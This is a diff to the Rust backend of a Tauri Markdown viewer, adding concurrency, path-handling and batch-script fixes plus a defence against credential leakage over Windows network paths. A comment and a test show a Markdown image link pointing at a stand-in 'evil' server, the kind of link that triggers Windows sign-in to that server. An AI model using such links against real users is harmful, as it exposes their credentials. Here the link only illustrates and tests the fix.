@@ -73,6 +73,10 @@ struct Settings {
 }
 
 fn save_session(app: &AppHandle) {
+    // Windows builds each window on its own thread, so several can get here at once; without
+    // the lock two writers could interleave and leave a file that no longer parses.
+    static WRITING: Mutex<()> = Mutex::new(());
+    let _guard = WRITING.lock().unwrap();
     let state = app.state::<AppState>();
     if state.quitting.load(Ordering::Relaxed) {
         return;
@@ -146,7 +150,13 @@ fn new_window(app: &AppHandle, path: Option<String>) {
                     save_session(&app);
                 }
             }
-            Err(e) => log::error!("could not create window: {e}"),
+            Err(e) => {
+                log::error!("could not create window: {e}");
+                // Forget the reservation, or the file would count as open in a window that never came.
+                state.docs.lock().unwrap().remove(&label);
+                state.pending.lock().unwrap().remove(&label);
+                save_session(&app);
+            }
         }
     };
     // On Windows, building a window on the main thread from an event handler (a menu click, say)
@@ -169,8 +179,7 @@ fn set_tabs(app: &AppHandle, tabs: bool) {
 
 /// Show `path`: focus the window already showing it, reuse an empty window, or open a new one.
 fn open_document(app: &AppHandle, path: PathBuf) {
-    // dunce: on Windows a plain canonicalize() yields \\?\C:\… paths, which read badly in menus and URLs.
-    let path = dunce::canonicalize(&path).unwrap_or(path);
+    let path = local_path(dunce::canonicalize(&path).unwrap_or(path));
     if !path.is_file() {
         log::warn!("not a file: {}", path.display());
         return;
@@ -178,12 +187,11 @@ fn open_document(app: &AppHandle, path: PathBuf) {
     let path = path.to_string_lossy().into_owned();
     let state = app.state::<AppState>();
     let windows = app.webview_windows();
-    let (existing, empty) = {
+    let (existing, empties) = {
         let docs = state.docs.lock().unwrap();
         let existing = docs.iter().find(|(_, p)| **p == path).map(|(l, _)| l.clone());
-        let mut empties: Vec<&String> = windows.keys().filter(|l| !docs.contains_key(*l)).collect();
-        empties.sort_by_key(|l| !windows[*l].is_focused().unwrap_or(false)); // focused first
-        (existing, empties.first().map(|l| (*l).clone()))
+        let empties: Vec<String> = windows.keys().filter(|l| !docs.contains_key(*l)).cloned().collect();
+        (existing, empties)
     };
     if let Some(label) = existing {
         // No window yet means it is still being created (see `new_window`); it will show the file.
@@ -192,14 +200,28 @@ fn open_document(app: &AppHandle, path: PathBuf) {
         }
         return;
     }
+    // The focused empty window if there is one. Asked outside the `docs` lock: off the main
+    // thread `is_focused` waits for it, and the main thread may be waiting for `docs`.
+    let empty = empties.iter().find(|l| windows[*l].is_focused().unwrap_or(false)).or(empties.first()).cloned();
     match empty {
         Some(label) => {
             log::info!("open {path} in empty window {label}");
             state.pending.lock().unwrap().insert(label.clone(), path.clone());
+            // Claim the window now, so the next file of a batch does not pick it as well.
+            state.docs.lock().unwrap().insert(label.clone(), path.clone());
             bring_forward(&windows[&label]);
             let _ = app.emit_to(&label, "open-file", &path);
         }
         None => new_window(app, Some(path)),
+    }
+}
+
+/// `\\?\UNC\server\share\…` (what canonicalize returns for a network path, and dunce leaves
+/// alone) as the plain `\\server\share\…`, which is what URLs and menus can carry.
+fn local_path(path: PathBuf) -> PathBuf {
+    match path.to_str().and_then(|p| p.strip_prefix(r"\\?\UNC\")) {
+        Some(rest) => PathBuf::from(format!(r"\\{rest}")),
+        None => path,
     }
 }
 
@@ -245,16 +267,22 @@ fn take_pending_file(window: Window, state: State<'_, AppState>) -> Option<Strin
     pending.or_else(|| state.docs.lock().unwrap().get(window.label()).cloned())
 }
 
-/// A menu shortcut the page caught (see the keydown handler in index.html): act as if the
-/// item had been clicked. Only plain item ids, not the `recent:<path>` entries.
+/// The menu items the page's keydown handler (index.html) may trigger.
+const SHORTCUT_IDS: [&str; 17] = [
+    "new", "open", "reload", "print", "close", "quit", "back", "forward", "toc", "theme", "fit-tables",
+    "review", "comment", "zoom-in", "zoom-out", "zoom-reset", "fullscreen",
+];
+
+/// A menu shortcut the page caught: act as if the item had been clicked. The Mac's native
+/// shortcuts work, so there the page never asks.
 #[tauri::command]
 fn menu_command(app: AppHandle, id: String) {
-    if !id.contains(':') {
-        // On the main thread, like a real menu event: creating a window from a command's own
-        // thread deadlocks on Windows.
-        let handle = app.clone();
-        let _ = app.run_on_main_thread(move || on_menu(&handle, &id));
+    if cfg!(target_os = "macos") || !SHORTCUT_IDS.contains(&id.as_str()) {
+        return;
     }
+    // On the main thread, like a real menu event.
+    let handle = app.clone();
+    let _ = app.run_on_main_thread(move || on_menu(&handle, &id));
 }
 
 /// Watch `path` (via its parent directory, so editors that save by rename are seen too)
@@ -366,7 +394,17 @@ fn mime_for(path: &str) -> &'static str {
 
 /// `mdv://localhost/<absolute path>` serves any local file, so the page can fetch the
 /// document and resolve relative images and links against it with ordinary URL logic.
-fn serve_local_file(request: Request<Vec<u8>>) -> Response<Vec<u8>> {
+/// For a Windows network or device path (`\\server\share\…`, `//server/share/…`, `\\?\…`),
+/// its `\\server\share\` prefix in lower case; `None` for an ordinary local path.
+#[cfg(any(windows, test))]
+fn unc_share(path: &str) -> Option<String> {
+    let path = path.replace('/', "\\");
+    let mut parts = path.strip_prefix(r"\\")?.split('\\');
+    let (server, share) = (parts.next().unwrap_or(""), parts.next().unwrap_or(""));
+    Some(format!(r"\\{server}\{share}\").to_lowercase())
+}
+
+fn serve_local_file(app: &AppHandle, label: &str, request: Request<Vec<u8>>) -> Response<Vec<u8>> {
     let path = percent_encoding::percent_decode_str(request.uri().path())
         .decode_utf8_lossy()
         .into_owned();
@@ -379,6 +417,19 @@ fn serve_local_file(request: Request<Vec<u8>>) -> Response<Vec<u8>> {
     #[cfg(windows)]
     let origin = "http://tauri.localhost";
     let builder = Response::builder().header("Access-Control-Allow-Origin", origin);
+    // Reading a network path makes Windows sign in to that server, so a document could leak the
+    // user's credentials by naming a server of its own (`![](http://mdv.localhost///evil/x/a.png)`).
+    // Network paths are therefore served only from the share the window's own document is on.
+    #[cfg(windows)]
+    if let Some(share) = unc_share(&path) {
+        let doc_share = app.state::<AppState>().docs.lock().unwrap().get(label).and_then(|d| unc_share(d));
+        if doc_share.as_deref() != Some(share.as_str()) {
+            log::warn!("mdv:// refused network path {path}");
+            return builder.status(403).header("Content-Type", "text/plain; charset=utf-8").body(b"network path refused".to_vec()).unwrap();
+        }
+    }
+    #[cfg(not(windows))]
+    let _ = (app, label);
     let result = std::fs::read(&path);
     log::debug!("mdv:// {} -> {}", path, if result.is_ok() { "200" } else { "404" });
     match result {
@@ -649,10 +700,18 @@ fn prompt_default_app(app: &AppHandle) {
 const CMD_TEMPLATE: &str = include_str!("../cli/mdview.cmd");
 
 /// The batch file for an app installed at `exe`, with the CRLF line endings cmd.exe expects.
+/// `local` is `%LOCALAPPDATA%`: an app under it (the installer's default) is named through that
+/// variable, which keeps the file ASCII. cmd.exe reads batch files in the console's code page,
+/// so a user name with other characters written out literally would not survive.
 #[cfg(any(windows, test))]
-fn cmd_script(exe: &str) -> String {
+fn cmd_script(exe: &str, local: &str) -> String {
     // A percent sign in the path would otherwise start a variable reference.
-    CMD_TEMPLATE.replace("\r\n", "\n").replace("__EXE__", &exe.replace('%', "%%")).replace('\n', "\r\n")
+    let literal = |s: &str| s.replace('%', "%%");
+    let app = match exe.get(..local.len()).zip(exe.get(local.len()..)) {
+        Some((head, tail)) if !local.is_empty() && head.eq_ignore_ascii_case(local) && tail.starts_with('\\') => format!("%LOCALAPPDATA%{}", literal(tail)),
+        _ => literal(exe),
+    };
+    CMD_TEMPLATE.replace("\r\n", "\n").replace("__EXE__", &app).replace('\n', "\r\n")
 }
 
 #[cfg(windows)]
@@ -672,7 +731,7 @@ fn install_cli() -> Result<String, String> {
     let dir = if windows_apps.is_dir() { windows_apps } else { local.join("Programs").join("mdview") };
     std::fs::create_dir_all(&dir).map_err(|e| format!("could not create {}: {e}", dir.display()))?;
     let target = dir.join("mdview.cmd");
-    std::fs::write(&target, cmd_script(&exe)).map_err(|e| format!("could not write {}: {e}", target.display()))?;
+    std::fs::write(&target, cmd_script(&exe, &local.to_string_lossy())).map_err(|e| format!("could not write {}: {e}", target.display()))?;
     log::info!("installed {}", target.display());
 
     // Windows compares paths without regard to case or a trailing separator.
@@ -745,11 +804,9 @@ fn build_menu(app: &AppHandle) -> tauri::Result<()> {
     #[cfg(not(target_os = "macos"))]
     let file = file.item(&MenuItemBuilder::with_id("quit", "Exit").accelerator("CmdOrCtrl+Q").build(app)?);
     let file = file.build()?;
-    let edit = SubmenuBuilder::new(app, "Edit");
-    // Undo and Redo only exist as native menu items on the Mac; the webview handles Ctrl+Z itself.
-    #[cfg(target_os = "macos")]
-    let edit = edit.undo().redo().separator();
-    let edit = edit.cut().copy().paste().select_all().separator().item(&find).item(&find_next).item(&find_prev).build()?;
+    let edit = SubmenuBuilder::new(app, "Edit")
+        .undo().redo().separator().cut().copy().paste().select_all().separator().item(&find).item(&find_next).item(&find_prev)
+        .build()?;
     let view = SubmenuBuilder::new(app, "View")
         .item(&back).item(&forward).separator().item(&toc).item(&theme).item(&fit_tables).separator().item(&review).item(&comment).separator().item(&zoom_in).item(&zoom_out).item(&zoom_reset).separator();
     #[cfg(target_os = "macos")]
@@ -816,6 +873,13 @@ fn on_menu(app: &AppHandle, id: &str) {
         "default-app" => prompt_default_app(app),
         #[cfg(not(target_os = "macos"))]
         "quit" => app.exit(0),
+        // Ctrl+W; the native Close item is Alt+F4 here.
+        #[cfg(not(target_os = "macos"))]
+        "close" => {
+            if let Some(w) = focused_window(app) {
+                let _ = w.close();
+            }
+        }
         #[cfg(not(target_os = "macos"))]
         "fullscreen" => {
             if let Some(w) = focused_window(app) {
@@ -875,7 +939,7 @@ pub fn run() {
         .plugin(tauri_plugin_updater::Builder::new().build())
         .plugin(tauri_plugin_process::init())
         .manage(AppState::default())
-        .register_uri_scheme_protocol("mdv", |_ctx, request| serve_local_file(request))
+        .register_uri_scheme_protocol("mdv", |ctx, request| serve_local_file(ctx.app_handle(), ctx.webview_label(), request))
         .invoke_handler(tauri::generate_handler![take_pending_file, menu_command, watch_file, open_dialog, load_review, save_review])
         .on_window_event(|window, event| {
             let app = window.app_handle();
@@ -983,14 +1047,40 @@ mod windows_cli_tests {
 
     #[test]
     fn cmd_script_names_the_app_and_uses_crlf() {
-        let script = cmd_script(r"C:\Users\50% off\Markdown Viewer\markdown-viewer.exe");
-        assert!(script.contains("set \"APP=C:\\Users\\50%% off\\Markdown Viewer\\markdown-viewer.exe\"\r\n"), "{script}");
+        let script = cmd_script(r"D:\Apps\50% off\Markdown Viewer\markdown-viewer.exe", r"C:\Users\me\AppData\Local");
+        assert!(script.contains("set \"APP=D:\\Apps\\50%% off\\Markdown Viewer\\markdown-viewer.exe\"\r\n"), "{script}");
         assert!(!script.contains("__EXE__"));
         assert!(script.starts_with("@echo off\r\n"));
         assert!(!script.replace("\r\n", "").contains(['\r', '\n']), "mixed line endings");
         for label in [":check", ":run", ":usage"] {
             assert!(script.contains(&format!("\r\n{label}\r\n")), "{label}");
         }
+    }
+
+    #[test]
+    fn cmd_script_stays_ascii_under_local_app_data() {
+        let script = cmd_script(r"c:\users\Zoë\AppData\Local\Markdown Viewer\markdown-viewer.exe", r"C:\Users\Zoë\AppData\Local");
+        assert!(script.contains("set \"APP=%LOCALAPPDATA%\\Markdown Viewer\\markdown-viewer.exe\"\r\n"), "{script}");
+        assert!(script.is_ascii());
+        // A sibling directory that merely starts with the same text is not under it.
+        assert!(!cmd_script(r"C:\Local2\app.exe", r"C:\Local").contains("%LOCALAPPDATA%"));
+    }
+
+    #[test]
+    fn unc_share_finds_network_and_device_paths() {
+        assert_eq!(unc_share("C:/Users/me/a.md"), None);
+        assert_eq!(unc_share(r"C:\Users\me\a.md"), None);
+        assert_eq!(unc_share("//Evil.example/s/a.png").as_deref(), Some(r"\\evil.example\s\"));
+        assert_eq!(unc_share(r"\\Mac\Home\notes\a.md").as_deref(), Some(r"\\mac\home\"));
+        assert_eq!(unc_share(r"\\mac\home\img\b.png"), unc_share("//Mac/Home/a.md"));
+        assert_ne!(unc_share(r"\\?\UNC\Mac\Home\a.md"), unc_share(r"\\Mac\Home\a.md"));
+        assert!(unc_share(r"\\.\pipe\x").is_some());
+    }
+
+    #[test]
+    fn local_path_drops_the_verbatim_unc_prefix() {
+        assert_eq!(local_path(PathBuf::from(r"\\?\UNC\Mac\Home\a.md")), PathBuf::from(r"\\Mac\Home\a.md"));
+        assert_eq!(local_path(PathBuf::from("/Users/me/a.md")), PathBuf::from("/Users/me/a.md"));
     }
 }
 
